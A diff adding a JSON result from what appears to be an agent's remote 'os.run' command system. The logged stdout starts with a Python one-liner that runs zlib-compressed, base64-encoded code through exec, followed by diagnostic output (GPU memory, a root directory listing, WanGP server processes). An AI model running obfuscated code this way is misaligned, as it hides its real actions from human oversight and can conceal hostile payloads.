@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261205-pha-018",
+  "replyTo": "task-20261205-pha-018",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-05T11:32:19.794748+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJx1VO2OokgU/e9TEP6MZrsNH9o7uDFZoUcoQdJiC0g7mUAVDdVAQaBQ8em3aHV2Z5Mhgbq53+fcWwxwUZU15Zo2quoSxk0zcHY2N+f4qqNpSWTuEXIH/uYVhU38NPkrPsdweJXH0dMExbBE8fCLVuQU6kqHNPWCvNUJFspH4NsXjahd6E0F07DFPZMjyc6hvG4hcVtz2eCIBFWg56nl2zTcggZggULfzSHJaCCr4ovvCqF3ruJiyU6ltQp0QtszDTzxyHxa5Nt5oF3jgkLpIm8pvHj2BeFzG0lpvvecHOIVsnQ7hYYjwsJ9j2RXgIYrvLhOh7xdg3R3gp7FHespN7fTC9KdI/I3LZSdLvQXpbnNzD43MNSU4asirEYAs1qSIlgiSqMMbSxJEZGhsnd9NPGUwucN9l9LE2iLBOjMpi0U8BsO9sXyEn5iED8APuHIWCeWd2a1FtiU+5oNBs/gD0tycoSVFnnnBhinJNTdNNAWdH1pknsM0H7bV7L+mBwD3ZUsaSpG+il519Qy8JYZ0AQR5EKzl5YnZLhd4CoMv3NiHCiusRKD7VkI/PTOV2URWwh6TIsy6fFBY1VFZFP2vJqbis0+b5GW/rIHFlmJEU4jUKxSKCXY0gDddwwzUQmbyQloYhrgBUESOllEna469SvQ+/ltEut18yfj/sJ8jkDv90HMLcOpIjY7NqOeJwq1RWYaP3MVQENyIC9aaGTkF6622f95wP72/LH3VQH5q9y/83XbB1Ynj407D1m/E9kVZzn/Mhrf1n80OvD8AMXvXNOkwwbWuKIPHMVFXLZ0/iSMZgOOPTW7W/9etnHdkuEbzyL4B/4R8w81r80Ouyaum0MVdkVIDmNmPGD0I0bSdCoqvV/JPltaY0iNsqFm3GlpDDNMkjkp73atJCSG9PVWX5wyXV2W9G9RmYwVeTz5OhYlpuSunX5nAkWYzP/T2/M3195Z1gMHw4q2dfyDJapYrte6jRmy+PxTvBW5naNPoFWNCR3WY5aW6d5mkiQI368m/M596uO6nt38+G+Ow5q5q98eZUGYMfeeS/ZDGg3+Ado8jCE=')).decode())\n100 %, 29040 MiB\ntotal 1756\ndrwxr-xr-x  3 root root    4096 Dec  5 10:06 .\ndrwxr-xr-x 27 root root    4096 Dec  5 11:03 ..\ndrwxr-xr-x 35 root root    4096 Dec  5 09:26 mcp_workspaces\n-rw-r--r--  1 root root 1782086 Nov 28 14:37 wangp_dojo_src_control_audio1.wav\n\n1289 /root/WanGP/venv/bin/python /root/WanGP/wgp.py --profile 1 --server-port 7860 --auth --mcp-webui --mcp-host 127.0.0.1 --mcp-port 7866 --mcp-allow-read-file-system --output-dir /root/WanGP/outputs\n1512 /root/WanGP/venv/bin/python /root/WanGP/wgp.py --profile 1 --server-port 7860 --auth --mcp-webui --mcp-host 127.0.0.1 --mcp-port 7866 --mcp-allow-read-file-system --output-dir /root/WanGP/outputs\n34825 bash -c pgrep -af 'wgp.py' | head -4; ps -o etime,time,stat -p $(pgrep -f 'wgp.py' | head -1) 2>/dev/null\n    ELAPSED     TIME STAT\n   02:06:22 00:00:00 Ss\n\n\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261205-150219.log",
+    "duration_ms": 5560,
+    "success": true
+  }
+}
